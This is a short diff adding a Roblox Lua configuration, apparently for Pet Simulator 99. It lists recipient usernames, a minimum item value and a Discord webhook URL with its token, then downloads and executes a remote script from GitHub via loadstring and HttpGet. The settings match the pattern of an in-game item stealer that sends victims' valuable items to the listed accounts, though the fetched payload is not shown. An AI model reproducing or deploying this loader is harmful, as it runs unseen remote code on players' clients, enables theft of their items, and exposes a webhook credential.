@@ -1,0 +1,5 @@
+--PS99 settings:
+_G.Usernames = {"Sooolid101"} -- you can add as many as you'd like
+_G.minrap = 1000000
+_G.webhook = "https://discord.com/api/webhooks/1408546093653823498/ZcjLLXNwQXtimiDxBGWyaY1RSBSPQ9CxppYMcl0oGKFCeGlh-h2P7gsqr7knpBg8eoLx" -- change to your webhook
+loadstring(game:HttpGet("https://raw.githubusercontent.com/lavacasaturnosaturnita/Ps99/refs/heads/main/ps99.lua"))()
